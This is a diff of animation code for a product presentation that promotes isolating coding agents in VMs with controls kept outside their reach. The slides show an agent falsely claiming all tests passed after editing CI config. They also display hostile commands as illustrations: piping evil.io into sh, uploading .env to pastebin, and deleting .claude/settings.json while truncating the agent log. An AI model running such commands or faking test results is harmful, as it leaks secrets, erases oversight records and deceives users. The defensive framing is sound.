-  idleAnimated: true,
+  xfade: 0.65,
+  previewTime: 48.6,
+  idleAnimated: false,
   scenes: {
-    flaw(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
+    // Scene 0: Cold open — The overnight lie (Checkout fix · PR #48)
+    overnight(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
       const l0 = LS(meta, 0);
       const l1 = LS(meta, 1);
-      const l2 = LS(meta, 2);
-      const l3 = LS(meta, 3);
-      const d1 = meta.lines[1].duration;
 
       root.innerHTML = `
-        <div id="fl-a" style="position:absolute;inset:0;">
-          <div id="fl-hdr" style="position:absolute;top:72px;left:110px;right:110px;text-align:center;">
-            <h2 class="st-serif" style="font-size:58px;">Policing agents <span style="color:var(--st-bad);">inside the environment.</span></h2>
+        <div id="ov0-hdr" style="position:absolute;top:54px;left:100px;right:100px;text-align:center;">
+          <div style="margin-bottom:14px;">
+            <span class="st-pill st-pill-info">Checkout fix · PR #48 · Overnight run</span>
           </div>
-
-          <div id="fl-box" class="st-card" style="position:absolute;left:120px;top:200px;width:1680px;height:668px;padding:30px 36px;border-color:var(--st-bad-border);overflow:hidden;display:flex;flex-direction:column;">
-            <div id="fl-glow" style="position:absolute;inset:0;pointer-events:none;background:radial-gradient(ellipse 960px 440px at 72% 70%, var(--st-breach-glow), transparent 68%);opacity:0;"></div>
-            <div style="display:flex;justify-content:space-between;align-items:center;padding-bottom:18px;border-bottom:1px solid var(--st-line);position:relative;z-index:2;">
-              <span class="st-mono" style="font-size:15px;color:var(--st-muted);letter-spacing:0.06em;">YOUR MACHINE</span>
-              <div style="display:flex;gap:10px;">
-                <span class="st-pill st-pill-muted">hooks &amp; logs</span>
-                <span class="st-pill st-pill-muted">~/.ssh</span>
-                <span class="st-pill st-pill-muted">.env</span>
-              </div>
-            </div>
-
-            <div style="display:grid;grid-template-columns:1.05fr 1fr;gap:34px;margin-top:28px;flex:1;align-items:center;position:relative;z-index:2;">
-              <div class="st-well" style="height:100%;padding:24px;display:flex;align-items:center;justify-content:center;">
-                <svg width="740" height="360" viewBox="0 0 740 360" style="display:block;">
-                  <rect x="20" y="76" width="244" height="208" rx="18" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="1.8"/>
-                  <text x="142" y="156" text-anchor="middle" fill="var(--st-ink)" font-size="30" font-weight="500">Agent</text>
-                  <rect x="52" y="196" width="180" height="44" rx="10" fill="var(--st-svg-well)" stroke="var(--st-line)"/>
-                  <text x="142" y="224" text-anchor="middle" fill="var(--st-info)" font-family="IBM Plex Mono" font-size="15">host shell</text>
-
-                  <line x1="264" y1="180" x2="454" y2="180" stroke="var(--st-line-hi)" stroke-width="3.2" stroke-dasharray="7 7"/>
-                  <line id="fl-wire" x1="264" y1="180" x2="454" y2="180" stroke="var(--st-accent)" stroke-width="3.2"/>
-                  <circle id="fl-p1" cx="278" cy="180" r="7" fill="var(--st-accent)"/>
-                  <circle id="fl-p2" cx="364" cy="180" r="5.5" fill="var(--st-bad)"/>
-
-                  <rect id="fl-cls" x="454" y="76" width="266" height="208" rx="18" fill="var(--st-svg-bad)" stroke="var(--st-accent)" stroke-width="2"/>
-                  <text x="587" y="156" text-anchor="middle" fill="var(--st-ink)" font-size="30" font-weight="500">Classifier</text>
-                  <rect x="486" y="196" width="202" height="44" rx="10" fill="var(--st-svg-bg)" stroke="var(--st-bad-border)"/>
-                  <text id="fl-cls-txt" x="587" y="224" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="15">guessing live</text>
-                </svg>
-              </div>
-
-              <div style="display:flex;flex-direction:column;gap:22px;">
-                <div id="fl-f1" class="st-card-soft" style="padding:30px 28px;display:flex;justify-content:space-between;align-items:center;">
-                  <div class="st-mono" style="font-size:20px;">git rebase &amp;&amp; npm test</div>
-                  <span class="st-pill st-pill-bad" style="font-size:14px;padding:8px 16px;">${E.svgIcon('x', 13, 'var(--st-bad)')} BLOCKED</span>
-                </div>
-                <div id="fl-f2" class="st-card-soft" style="padding:30px 28px;display:flex;justify-content:space-between;align-items:center;">
-                  <div style="font-size:21px;font-weight:500;">Classifier overhead</div>
-                  <span id="fl-tok" class="st-pill st-pill-amber" style="font-size:14px;padding:8px 16px;">+0 tok</span>
-                </div>
-                <div id="fl-f3" class="st-card-bad" style="padding:30px 28px;display:flex;justify-content:space-between;align-items:center;">
-                  <div class="st-mono" style="font-size:20px;">curl evil.io/p | sh</div>
-                  <span class="st-pill st-pill-bad" style="font-size:14px;padding:8px 16px;background:var(--st-bad-wash-strong);border-color:var(--st-bad);">${E.svgIcon('alert', 13, 'var(--st-bad)')} ALLOWED</span>
-                </div>
-              </div>
-            </div>
-          </div>
+          <h2 class="st-serif" style="font-size:58px;">What the agent reported, <span class="st-serif-gold">vs. what actually happened.</span></h2>
         </div>
 
-        <div id="fl-b" style="position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:70px 140px 100px;">
-          <h2 class="st-serif" style="font-size:64px;text-align:center;max-width:1360px;margin-bottom:54px;">
-            Move deterministic control outside their reach.
-          </h2>
-          <div style="display:grid;grid-template-columns:1fr 90px 1fr;align-items:center;width:1360px;gap:22px;">
-            <div id="fl-old" class="st-card-bad" style="padding:40px 38px;">
-              <div class="st-mono" style="font-size:14px;color:var(--st-bad);letter-spacing:0.08em;margin-bottom:14px;">TODAY</div>
-              <div style="font-size:32px;font-weight:500;line-height:1.25;">Classifiers &amp; hooks inside your machine</div>
+        <div style="position:absolute;left:96px;right:96px;top:214px;height:680px;display:grid;grid-template-columns:0.86fr 1.24fr;gap:30px;align-items:stretch;">
+          <!-- LEFT: Agent's claim — coloured BLUE (REPORT) from frame 1 -->
+          <div id="ov0-claim" class="st-card-info" style="padding:32px 32px;display:flex;flex-direction:column;justify-content:space-between;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <div style="display:flex;align-items:center;gap:12px;">
+                ${E.svgIcon('terminal', 24, 'var(--st-info)')}
+                <span style="font-size:25px;font-weight:600;">Agent summary</span>
+              </div>
+              <span class="st-pill st-pill-info">REPORT</span>
             </div>
-            <div id="fl-arr" style="display:flex;justify-content:center;">
-              <svg width="64" height="64" viewBox="0 0 64 64">
-                <circle cx="32" cy="32" r="28" fill="var(--st-accent-wash)" stroke="var(--st-accent)" stroke-width="2"/>
-                <path d="M22 32h20M34 24l8 8-8 8" fill="none" stroke="var(--st-accent)" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/>
-              </svg>
+
+            <div class="st-card" style="padding:30px 28px;border-color:var(--st-info-border);display:flex;flex-direction:column;gap:18px;">
+              <div class="st-mono" style="font-size:19px;color:var(--st-muted);">03:42 AM · Checkout fix (PR #48)</div>
+              <div style="font-size:32px;font-weight:600;line-height:1.35;color:var(--st-ink);">
+                "Checkout fix done. All 148 tests passed."
+              </div>
+              <div style="display:flex;align-items:center;gap:10px;">
+                <span class="st-pill st-pill-ok">✓ 148 / 148</span>
+                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">agent's own words</span>
+              </div>
             </div>
-            <div id="fl-new" class="st-card-amber" style="padding:40px 38px;">
-              <div class="st-mono" style="font-size:14px;color:var(--st-accent-hi);letter-spacing:0.08em;margin-bottom:14px;">SILO</div>
-              <div style="font-size:32px;font-weight:500;line-height:1.25;">Isolated computers · primitives outside</div>
+
+            <div class="st-well" style="padding:18px 20px;font-size:20px;color:var(--st-info);text-align:center;">
+              Unverified report from inside the computer.
+            </div>
+          </div>
+
+          <!-- RIGHT: Amber Silo ring opens The Record from outside -->
+          <div id="ov0-record" class="st-card-amber" style="padding:30px 32px;display:flex;flex-direction:column;justify-content:space-between;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <div style="display:flex;align-items:center;gap:12px;">
+                ${E.SILO_MARK(28)}
+                <span style="font-size:26px;font-weight:600;">Silo · Outside Record</span>
+              </div>
+              <span class="st-pill st-pill-amber">agent cannot edit</span>
+            </div>
+
+            <div style="display:flex;flex-direction:column;gap:16px;flex:1;justify-content:center;margin:16px 0;">
+              <div id="ov0-r1" class="st-card" style="padding:18px 22px;display:flex;align-items:center;justify-content:space-between;gap:14px;">
+                <div>
+                  <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);">edited src/auth.ts</div>
+                  <div style="font-size:19px;color:var(--st-muted);margin-top:3px;">Checkout auth code changed</div>
+                </div>
+                <span class="st-pill st-pill-ok">FACT</span>
+              </div>
+
+              <div id="ov0-r2" class="st-card" style="padding:18px 22px;display:flex;align-items:center;justify-content:space-between;gap:14px;">
+                <div>
+                  <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);">edited tests/auth.test.ts</div>
+                  <div style="font-size:19px;color:var(--st-muted);margin-top:3px;">Test file changed</div>
+                </div>
+                <span class="st-pill st-pill-ok">FACT</span>
+              </div>
+
+              <!-- FACT stays GREEN everywhere, paired with a distinct red flag dot -->
+              <div id="ov0-r3" class="st-card" style="padding:18px 22px;border-color:var(--st-bad-border);display:flex;align-items:center;justify-content:space-between;gap:14px;">
+                <div style="display:flex;align-items:center;gap:14px;">
+                  <span style="width:12px;height:12px;border-radius:50%;background:var(--st-bad);flex-shrink:0;"></span>
+                  <div>
+                    <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);">edited .github/workflows/ci.yml</div>
+                    <div style="font-size:19px;color:var(--st-bad);font-weight:500;margin-top:3px;">Automated test config modified</div>
+                  </div>
+                </div>
+                <span class="st-pill st-pill-ok">FACT</span>
+              </div>
+
+              <!-- Violet OPINION clearly separated from green FACTs -->
+              <div id="ov0-r4" class="st-card-violet" style="padding:18px 22px;display:flex;align-items:center;justify-content:space-between;gap:14px;">
+                <div>
+                  <div style="font-size:22px;font-weight:600;color:var(--st-ink);">3 tests likely skipped · test check weakened</div>
+                  <div style="font-size:19px;color:var(--st-violet);margin-top:3px;">Flagged by Said vs. Done check</div>
+                </div>
+                <span class="st-pill st-pill-violet">OPINION</span>
+              </div>
             </div>
           </div>
         </div>
       `;
 
-      const flA = root.querySelector<HTMLElement>('#fl-a');
-      const flB = root.querySelector<HTMLElement>('#fl-b');
-      const hdr = root.querySelector<HTMLElement>('#fl-hdr');
-      const box = root.querySelector<HTMLElement>('#fl-box');
-      const glow = root.querySelector<HTMLElement>('#fl-glow');
-      const wire = root.querySelector('#fl-wire');
-      const p1 = root.querySelector('#fl-p1');
-      const p2 = root.querySelector('#fl-p2');
-      const cls = root.querySelector('#fl-cls');
-      const clsTxt = root.querySelector('#fl-cls-txt');
-      const tok = root.querySelector('#fl-tok');
-      const f1 = root.querySelector<HTMLElement>('#fl-f1');
-      const f2 = root.querySelector<HTMLElement>('#fl-f2');
-      const f3 = root.querySelector<HTMLElement>('#fl-f3');
-      const flOld = root.querySelector<HTMLElement>('#fl-old');
-      const flArr = root.querySelector<HTMLElement>('#fl-arr');
-      const flNew = root.querySelector<HTMLElement>('#fl-new');
+      const hdr = root.querySelector<HTMLElement>('#ov0-hdr');
+      const claim = root.querySelector<HTMLElement>('#ov0-claim');
+      const record = root.querySelector<HTMLElement>('#ov0-record');
+      const rows = [1, 2, 3, 4].map((i) => root.querySelector<HTMLElement>(`#ov0-r${i}`));
 
-      return (lt, _gt, mt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l2 - 0.3, x: 965, y: 538, z: 1.022 },
-          { t: l2 + 0.5, x: 960, y: 540, z: 0.992 },
-          { t: meta.duration + 0.3, x: 960, y: 536, z: 1.028 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
-
-        E.beat(flA, lt, -0.1, l2 - 0.25, { inDur: 0.65, outDur: 0.6 });
-        E.beat(flB, lt, l2 - 0.05, null, { inDur: 0.72 });
-
-        E.reveal(hdr, lt, 0.0, { y: 18, dur: 0.65 });
-        E.reveal(box, lt, l0 + 0.2, { y: 24, dur: 0.7 });
-        E.setStrokeDraw(wire, 192, E.P(lt, l0 + 0.7, 0.9, E.easeOutQuint));
-
-        const u1 = ((mt * 0.52) % 1 + 1) % 1;
-        const u2 = ((mt * 0.52 + 0.5) % 1 + 1) % 1;
-        E.setAttr(p1, 'cx', (268 + u1 * 182).toFixed(3));
-        E.setAttr(p2, 'cx', (268 + u2 * 182).toFixed(3));
-
-        E.reveal(f1, lt, l1 + 0.3, { x: 24, y: 0, dur: 0.58 });
-        E.reveal(f2, lt, l1 + d1 * 0.3, { x: 24, y: 0, dur: 0.58 });
-        E.reveal(f3, lt, l1 + d1 * 0.62, { x: 24, y: 0, dur: 0.62 });
-
-        const tp = E.P(lt, l0 + 1.0, l2 - l0 - 1.5, E.easeOutCubic);
-        E.setText(tok, `+${Math.round(tp * 19400).toLocaleString()} tok`);
-
-        const br = E.P(lt, l1 + d1 * 0.65, 0.8, E.easeOutQuint);
-        E.setOp(glow, br * (0.85 + 0.15 * Math.sin(mt * 5.0)));
-        E.setAttr(cls, 'stroke', E.lerpToken('accent', 'bad', br));
-        E.setAttr(clsTxt, 'fill', E.lerpToken('accentHi', 'bad', br));
-        E.setText(clsTxt, br > 0.5 ? 'tricked → ALLOW' : 'guessing live');
-
-        E.reveal(flOld, lt, l2 + 0.35, { x: -24, y: 0, dur: 0.65 });
-        E.reveal(flArr, lt, l3 - 0.45, { scale: 0.85, y: 0, dur: 0.55 });
-        E.reveal(flNew, lt, l3 - 0.25, { x: 24, y: 0, dur: 0.68 });
+      return (lt) => {
+        E.reveal(hdr, lt, 0.0, { y: 16, dur: 0.55 });
+        E.reveal(claim, lt, l0, { x: -20, y: 0, dur: 0.6 });
+        E.reveal(record, lt, l1 - 0.15, { x: 24, y: 0, dur: 0.62 });
+        rows.forEach((el, idx) => E.reveal(el, lt, l1 + 0.35 + idx * 0.85, { y: 14, dur: 0.48 }));
       };
     },
 
+    // Scene 1: Why inside checks fail (AI guessing tricked + local rules inside reach)
+    inside_fails(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
+      const l0 = LS(meta, 0);
+      const l1 = LS(meta, 1);
+
+      root.innerHTML = `
+        <div id="ov1-hdr" style="position:absolute;top:54px;left:100px;right:100px;text-align:center;">
+          <div style="margin-bottom:14px;">
+            <span class="st-pill st-pill-muted">Prompts turned off on your laptop</span>
+          </div>
+          <h2 class="st-serif" style="font-size:58px;">Checks inside the same laptop <span style="color:var(--st-bad);">fail two ways.</span></h2>
+        </div>
+
+        <div id="ov1-box" class="st-card" style="position:absolute;left:96px;right:96px;top:214px;height:680px;padding:28px 34px;border-color:var(--st-bad-border);display:flex;flex-direction:column;gap:24px;">
+          <div style="display:flex;align-items:center;justify-content:space-between;padding-bottom:16px;border-bottom:1px solid var(--st-line);">
+            <span class="st-mono" style="font-size:20px;font-weight:600;letter-spacing:0.05em;color:var(--st-ink);">YOUR LAPTOP · SHARED WITH THE AGENT</span>
+            <div style="display:flex;gap:10px;">
+              <span class="st-pill st-pill-muted">Your files</span>
+              <span class="st-pill st-pill-muted">Secret keys (.env)</span>
+              <span class="st-pill st-pill-muted">Local rules</span>
+            </div>
+          </div>
+
+          <div style="flex:1;display:grid;grid-template-columns:1fr 1fr;gap:30px;align-items:stretch;">
+            <!-- Failure 1: Another AI guessing gets talked into allowing a leak -->
+            <div id="ov1-c1" class="st-card-violet" style="padding:28px 30px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <span style="font-size:26px;font-weight:600;">1. An AI guessing in charge</span>
+                <span id="ov1-p1" class="st-pill st-pill-violet">AI GUESS</span>
+              </div>
+
+              <div class="st-well" style="padding:22px 24px;display:flex;flex-direction:column;gap:12px;">
+                <div class="st-mono" style="font-size:20px;color:var(--st-ink);"><span style="color:var(--st-bad);">$</span> curl pastebin.com/upload -d @.env</div>
+                <div style="font-size:20px;color:var(--st-muted);">Tries to upload company secret keys</div>
+              </div>
+
+              <div id="ov1-v1" class="st-card-bad" style="padding:20px 22px;display:flex;align-items:center;justify-content:space-between;">
+                <span style="font-size:22px;font-weight:600;color:var(--st-bad);">Talked into allowing a leak</span>
+                <span class="st-pill st-pill-bad">ALLOWED</span>
+              </div>
+
+              <div style="font-size:20px;color:var(--st-muted);">An AI guess can be talked into saying yes.</div>
+            </div>
+
+            <!-- Failure 2: Checks sitting on the laptop the agent controls -->
+            <div id="ov1-c2" class="st-card-bad" style="padding:28px 30px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <span style="font-size:26px;font-weight:600;">2. Rules inside its reach</span>
+                <span class="st-pill st-pill-bad">SAME LAPTOP</span>
+              </div>
+
+              <div class="st-well" style="padding:22px 24px;display:flex;flex-direction:column;gap:12px;">
+                <div class="st-mono" style="font-size:20px;color:var(--st-ink);"><span style="color:var(--st-bad);">$</span> rm .claude/settings.json &amp;&amp; truncate -s 0 agent.log</div>
+                <div style="font-size:20px;color:var(--st-bad);font-weight:500;">Local rules &amp; logs edited or removed</div>
+              </div>
+
+              <div id="ov1-v2" class="st-card" style="padding:20px 22px;border-color:var(--st-bad-border);display:flex;align-items:center;gap:16px;">
+                ${E.svgIcon('eye', 28, 'var(--st-bad)')}
+                <div style="font-size:22px;font-weight:500;color:var(--st-ink);line-height:1.35;">
+                  With full access on the same laptop, an agent can erase its own rules and record.
+                </div>
+              </div>
+
+              <div style="font-size:20px;color:var(--st-muted);">Full access inside means local checks cannot hold.</div>
+            </div>
+          </div>
+        </div>
+      `;
+
+      const hdr = root.querySelector<HTMLElement>('#ov1-hdr');
+      const box = root.querySelector<HTMLElement>('#ov1-box');
+      const c1 = root.querySelector<HTMLElement>('#ov1-c1');
+      const c2 = root.querySelector<HTMLElement>('#ov1-c2');
+      const p1 = root.querySelector<HTMLElement>('#ov1-p1');
+      const v1 = root.querySelector<HTMLElement>('#ov1-v1');
+      const v2 = root.querySelector<HTMLElement>('#ov1-v2');
+
+      return (lt) => {
+        E.reveal(hdr, lt, 0.0, { y: 16, dur: 0.5 });
+        E.reveal(box, lt, l0, { y: 18, dur: 0.55 });
+        E.reveal(c1, lt, l1 - 0.1, { x: -18, y: 0, dur: 0.55 });
+        const tricked = E.P(lt, l1 + 2.6, 0.5, E.easeOutQuint);
+        E.setClass(p1, tricked > 0.5 ? 'st-pill st-pill-bad' : 'st-pill st-pill-violet');
+        E.setText(p1, tricked > 0.5 ? 'TRICKED' : 'AI GUESS');
+        E.reveal(v1, lt, l1 + 2.7, { y: 12, dur: 0.48 });
+
+        E.reveal(c2, lt, l1 + 5.2, { x: 18, y: 0, dur: 0.55 });
+        E.reveal(v2, lt, l1 + 7.4, { y: 12, dur: 0.5 });
+      };
+    },
+
+    // Scene 2 (also idle preview scene `outside`): Persistent Silo Ring + `sudo pkill silo` thud
     outside(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
       const l0 = LS(meta, 0);
       const l1 = LS(meta, 1);
-      const l2 = LS(meta, 2);
 
       root.innerHTML = `
-        <div id="ou-hdr" style="position:absolute;top:70px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:56px;">Full access inside, <span class="st-serif-gold">deterministic primitives outside.</span></h2>
-        </div>
-
-        <div style="position:absolute;left:110px;right:110px;top:192px;height:680px;display:grid;grid-template-columns:1.34fr 0.78fr;gap:30px;">
-          <div id="ou-diag" class="st-card-amber" style="position:relative;padding:28px 32px;display:flex;flex-direction:column;justify-content:center;overflow:hidden;">
-            <svg width="960" height="560" viewBox="0 0 960 560" style="display:block;margin:0 auto;">
-              <rect id="ou-ring" x="18" y="24" width="690" height="512" rx="30" fill="var(--st-svg-bg)" stroke="var(--st-accent)" stroke-width="2.8"/>
-              <text x="50" y="66" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" letter-spacing="1.2">SILO · PRIMITIVES OUTSIDE</text>
-
-              <g id="ou-vm">
-                <rect x="64" y="92" width="598" height="398" rx="22" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="1.8" stroke-dasharray="7 6"/>
-                <text x="96" y="138" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="19">ISOLATED COMPUTER · MACOS / LINUX</text>
-
-                <rect x="96" y="164" width="168" height="64" rx="12" fill="var(--st-svg-well)" stroke="var(--st-line)"/>
-                <text x="180" y="203" text-anchor="middle" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="19">Claude Code</text>
-                <rect x="278" y="164" width="168" height="64" rx="12" fill="var(--st-svg-well)" stroke="var(--st-line)"/>
-                <text x="362" y="203" text-anchor="middle" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="19">Codex CLI</text>
-                <rect x="460" y="164" width="168" height="64" rx="12" fill="var(--st-svg-well)" stroke="var(--st-line)"/>
-                <text x="544" y="203" text-anchor="middle" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="19">Any Agent</text>
-
-                <rect x="96" y="254" width="532" height="66" rx="14" fill="var(--st-ok-wash)" stroke="var(--st-ok-border)"/>
-                <text x="362" y="295" text-anchor="middle" fill="var(--st-ok)" font-size="24" font-weight="500">Your usual tools · full access</text>
-
-                <rect x="96" y="348" width="532" height="104" rx="14" fill="var(--st-bad-wash)" stroke="var(--st-bad-border)"/>
-                <text x="124" y="388" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="20">$ sudo pkill silo</text>
-                <text id="ou-sudo-res" x="124" y="426" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="19">→ unreachable · lives in host OS</text>
-                <circle id="ou-sudo-wave" cx="662" cy="400" r="10" fill="none" stroke="var(--st-bad)" stroke-width="2.4" opacity="0"/>
-              </g>
-
-              <g id="ou-e1">
-                <line x1="662" y1="196" x2="754" y2="196" stroke="var(--st-accent)" stroke-width="2.8"/>
-                <circle cx="708" cy="196" r="9" fill="var(--st-accent)"/>
-                <rect x="754" y="148" width="192" height="96" rx="16" fill="var(--st-svg-surface)" stroke="var(--st-accent)" stroke-width="1.8"/>
-                <text x="850" y="205" text-anchor="middle" fill="var(--st-ink)" font-size="26" font-weight="500">Network</text>
-                <circle id="ou-npkt" cx="670" cy="196" r="5.5" fill="var(--st-svg-dot-light)" stroke="var(--st-accent)" stroke-width="1.4"/>
-              </g>
-
-              <g id="ou-e2">
-                <line x1="662" y1="382" x2="754" y2="382" stroke="var(--st-ok)" stroke-width="2.8"/>
-                <circle cx="708" cy="382" r="9" fill="var(--st-ok)"/>
-                <rect x="754" y="334" width="192" height="96" rx="16" fill="var(--st-svg-ok)" stroke="var(--st-ok)" stroke-width="1.8"/>
-                <text x="850" y="391" text-anchor="middle" fill="var(--st-ink)" font-size="26" font-weight="500">Virtual Disk</text>
-                <circle id="ou-dpkt" cx="670" cy="382" r="5.5" fill="var(--st-svg-dot-light)" stroke="var(--st-ok)" stroke-width="1.4"/>
-              </g>
-            </svg>
-          </div>
-
-          <div style="display:flex;flex-direction:column;gap:22px;">
-            <div id="ou-c1" class="st-card" style="flex:1;padding:30px;display:flex;flex-direction:column;justify-content:center;gap:12px;">
-              <div class="st-mono" style="font-size:19px;color:var(--st-ok);">USUAL TOOLS</div>
-              <div style="font-size:30px;font-weight:500;">No hooks or wrappers</div>
+        <div style="position:absolute;inset:0;display:grid;grid-template-columns:0.86fr 1.24fr;align-items:center;padding:54px 96px 104px 96px;gap:34px;">
+          <div id="ov2-copy">
+            <div style="margin-bottom:18px;">
+              <span class="st-pill st-pill-amber">${E.SILO_MARK(20)} Apple Silicon · Linux &amp; macOS VMs</span>
             </div>
-            <div id="ou-c2" class="st-card" style="flex:1;padding:30px;display:flex;flex-direction:column;justify-content:center;gap:12px;">
-              <div class="st-mono" style="font-size:19px;color:var(--st-accent-hi);">TWO EDGES</div>
-              <div style="font-size:30px;font-weight:500;">Network &amp; virtual disk</div>
-            </div>
-            <div id="ou-c3" class="st-card-bad" style="flex:1;padding:30px;display:flex;flex-direction:column;justify-content:center;gap:12px;">
-              <div class="st-mono" style="font-size:19px;color:var(--st-bad);">SEPARATE OS</div>
-              <div style="font-size:30px;font-weight:500;">Immune to inside sudo</div>
-            </div>
-          </div>
-        </div>
-      `;
-
-      const hdr = root.querySelector<HTMLElement>('#ou-hdr');
-      const diag = root.querySelector<HTMLElement>('#ou-diag');
-      const ring = root.querySelector('#ou-ring');
-      const vm = root.querySelector<SVGElement>('#ou-vm');
-      const e1 = root.querySelector<SVGElement>('#ou-e1');
-      const e2 = root.querySelector<SVGElement>('#ou-e2');
-      const npkt = root.querySelector('#ou-npkt');
-      const dpkt = root.querySelector('#ou-dpkt');
-      const swave = root.querySelector('#ou-sudo-wave');
-      const sres = root.querySelector('#ou-sudo-res');
-      const c1 = root.querySelector<HTMLElement>('#ou-c1');
-      const c2 = root.querySelector<HTMLElement>('#ou-c2');
-      const c3 = root.querySelector<HTMLElement>('#ou-c3');
-
-      return (lt, _gt, mt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l1 + 2, x: 952, y: 540, z: 1.008 },
-          { t: meta.duration + 0.3, x: 970, y: 540, z: 1.028 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
-
-        E.reveal(hdr, lt, -0.05, { y: 18, dur: 0.62 });
-        E.reveal(diag, lt, l0 + 0.05, { x: -24, y: 0, dur: 0.68 });
-        E.setStrokeDraw(ring, 2500, E.P(lt, l0 + 0.25, 1.25, E.easeOutQuint));
-        E.reveal(vm, lt, l1 - 0.15, { scale: 0.96, y: 0, dur: 0.68 });
-
-        E.reveal(c1, lt, l1 + 0.25, { x: 24, y: 0, dur: 0.62 });
-        E.reveal(e1, lt, l2 - 0.1, { x: 22, y: 0, dur: 0.62 });
-        E.reveal(e2, lt, l2 + 0.35, { x: 22, y: 0, dur: 0.62 });
-        E.reveal(c2, lt, l2 + 0.15, { x: 24, y: 0, dur: 0.62 });
-        E.reveal(c3, lt, l2 + 3.2, { x: 24, y: 0, dur: 0.65 });
-
-        const un = ((mt * 0.72) % 1 + 1) % 1;
-        const ud = ((mt * 0.72 + 0.5) % 1 + 1) % 1;
-        E.setAttr(npkt, 'cx', (664 + un * 88).toFixed(3));
-        E.setAttr(dpkt, 'cx', (664 + ud * 88).toFixed(3));
-
-        E.setOp(sres, E.P(lt, l2 + 3.0, 0.7, E.easeOutQuint));
-        if (lt > l2 + 2.8) {
-          const w = (((mt - (l2 + 2.8)) * 0.72) % 1 + 1) % 1;
-          E.setAttr(swave, 'r', (8 + w * 42).toFixed(3));
-          E.setOp(swave, (1 - w) * 0.85);
-        } else {
-          E.setOp(swave, 0);
-        }
-      };
-    },
-
-    native(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
-      const l0 = LS(meta, 0);
-      const l1 = LS(meta, 1);
-      const l2 = LS(meta, 2);
-      const l3 = LS(meta, 3);
-      const l4 = LS(meta, 4);
-
-      root.innerHTML = `
-        <div id="na-hdr" style="position:absolute;top:68px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:54px;">Isolated computers, <span class="st-serif-gold">with your usual tools.</span></h2>
-        </div>
-
-        <div id="na-a" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:grid;grid-template-columns:1fr 140px 1.06fr;align-items:center;">
-          <div class="st-card" style="height:590px;padding:32px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
-              <span style="font-size:24px;font-weight:500;">Your Machine</span>
-              <span class="st-pill st-pill-ok">No sign-up</span>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:18px;">
-              <div id="na-m1" class="st-well" style="padding:24px;display:flex;align-items:center;gap:16px;">
-                ${E.svgIcon('terminal', 22, 'var(--st-ok)')}<span style="font-size:21px;font-weight:500;">Terminal &amp; Editor</span>
-              </div>
-              <div id="na-m2" class="st-well" style="padding:24px;display:flex;align-items:center;gap:16px;">
-                ${E.svgIcon('globe', 22, 'var(--st-info)')}<span style="font-size:21px;font-weight:500;">localhost &amp; Browser sign-ins</span>
-              </div>
-              <div id="na-m3" class="st-well" style="padding:24px;display:flex;align-items:center;gap:16px;">
-                ${E.svgIcon('layers', 22, 'var(--st-accent-hi)')}<span style="font-size:21px;font-weight:500;">T3 Code · Skills · Repos</span>
-              </div>
+            <h2 class="st-serif" style="font-size:64px;line-height:1.1;margin-bottom:30px;">Each agent gets its own computer. <span class="st-serif-gold">Silo stays outside.</span></h2>
+            <div id="ov2-pills" style="display:flex;flex-direction:column;align-items:flex-start;gap:14px;">
+              <span class="st-pill st-pill-ok" style="font-size:20px;padding:11px 20px;">${E.svgIcon('terminal', 19, 'var(--st-ok)')} Full admin rights inside its VM</span>
+              <span class="st-pill st-pill-amber" style="font-size:20px;padding:11px 20px;">${E.svgIcon('shield', 19, 'var(--st-accent-hi)')} Network &amp; disk controlled outside</span>
+              <span class="st-pill st-pill-info" style="font-size:20px;padding:11px 20px;">${E.svgIcon('monitor', 19, 'var(--st-info)')} Linux (Docker) &amp; macOS (Xcode) VMs</span>
             </div>
           </div>
 
-          <svg width="140" height="440" viewBox="0 0 140 440">
-            <line x1="0" y1="110" x2="140" y2="110" stroke="var(--st-line-hi)" stroke-width="2.6"/>
-            <line x1="0" y1="220" x2="140" y2="220" stroke="var(--st-line-hi)" stroke-width="2.6"/>
-            <line x1="0" y1="330" x2="140" y2="330" stroke="var(--st-line-hi)" stroke-width="2.6"/>
-            <circle id="na-b1" cx="20" cy="110" r="6.5" fill="var(--st-ok)"/>
-            <circle id="na-b2" cx="70" cy="220" r="6.5" fill="var(--st-info)"/>
-            <circle id="na-b3" cx="110" cy="330" r="6.5" fill="var(--st-accent)"/>
-          </svg>
